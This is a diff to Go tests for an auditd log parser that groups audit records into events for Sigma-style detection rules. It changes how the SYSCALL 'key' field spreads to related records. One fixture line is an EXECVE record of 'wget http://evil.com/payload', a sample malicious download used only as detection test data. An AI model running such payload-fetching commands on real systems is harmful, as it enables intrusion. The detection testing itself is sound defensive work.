@@ -175,9 +175,9 @@ func TestMapRecordToEventsRawFields(t *testing.T) {
 	if v := pathEvt.fields.Value("exe"); v.String != "/usr/bin/bash" {
 		t.Errorf("event[2] exe (from SYSCALL) = %q, want /usr/bin/bash", v.String)
 	}
-	// SYSCALL key should be available in PATH event
-	if v := pathEvt.fields.Value("key"); v.String != "etcwrite" {
-		t.Errorf("event[2] key (from SYSCALL) = %q, want etcwrite", v.String)
+	// The key stays on the SYSCALL event
+	if v := pathEvt.fields.Value("key"); v.Valid {
+		t.Errorf("event[2] key = %q, want none", v.String)
 	}
 
 	// PROCTITLE event: proctitle should be hex-decoded
@@ -244,6 +244,10 @@ func TestSigmaRuleCompatibility(t *testing.T) {
 	lines := []string{
 		`type=SYSCALL msg=audit(1775057806.000:701): syscall=59 pid=100 exe="/usr/bin/wget" key="susp_activity"`,
 		`type=EXECVE msg=audit(1775057806.000:701): argc=2 a0="wget" a1="http://evil.com/payload"`,
+		`type=CWD msg=audit(1775057806.000:701): cwd="/"`,
+		`type=PATH msg=audit(1775057806.000:701): item=0 name="/usr/bin/wget" nametype=NORMAL`,
+		`type=PATH msg=audit(1775057806.000:701): item=1 name="/lib64/ld-linux-x86-64.so.2" nametype=NORMAL`,
+		`type=PROCTITLE msg=audit(1775057806.000:701): proctitle=77676574`,
 	}
 
 	grouper := newRecordGrouper()
@@ -261,8 +265,14 @@ func TestSigmaRuleCompatibility(t *testing.T) {
 		t.Errorf("key = %q, want susp_activity", keyVal.String)
 	}
 
+	// Only that one, or the rule raises an alert per record.
+	for _, evt := range events[1:] {
+		if v := evt.fields.Value("key"); v.Valid {
+			t.Errorf("%s record has key %q, want none", evt.fields.Value("type").String, v.String)
+		}
+	}
+
 	// The EXECVE event should match: type=EXECVE, a0=wget
-	// AND have key from SYSCALL merged
 	execveEvt := events[1]
 	if v := execveEvt.fields.Value("type"); v.String != "EXECVE" {
 		t.Errorf("type = %q, want EXECVE", v.String)
@@ -270,8 +280,17 @@ func TestSigmaRuleCompatibility(t *testing.T) {
 	if v := execveEvt.fields.Value("a0"); v.String != "wget" {
 		t.Errorf("a0 = %q, want wget", v.String)
 	}
-	if v := execveEvt.fields.Value("key"); v.String != "susp_activity" {
-		t.Errorf("key (merged from SYSCALL) = %q, want susp_activity", v.String)
+}
+
+// Records that auditd itself writes a key on, such as the one for a new audit
+// rule, keep it.
+func TestRecordKeepsItsOwnKey(t *testing.T) {
+	path := filepath.Join(t.TempDir(), "audit.log")
+	writeLog(t, path, `type=CONFIG_CHANGE msg=audit(1.0:1): op=add_rule key="etcwrite" res=1`+"\n"+
+		`type=SYSCALL msg=audit(1.0:1): exe="/usr/sbin/auditctl" key=(null)`+"\n")
+	got := readAll(t, path)
+	if len(got) != 2 || got[0].Value("key").String != "etcwrite" || got[0].Value("exe").String != "/usr/sbin/auditctl" {
+		t.Errorf("events = %v, want CONFIG_CHANGE with its own key and the SYSCALL record's exe", got)
 	}
 }
 
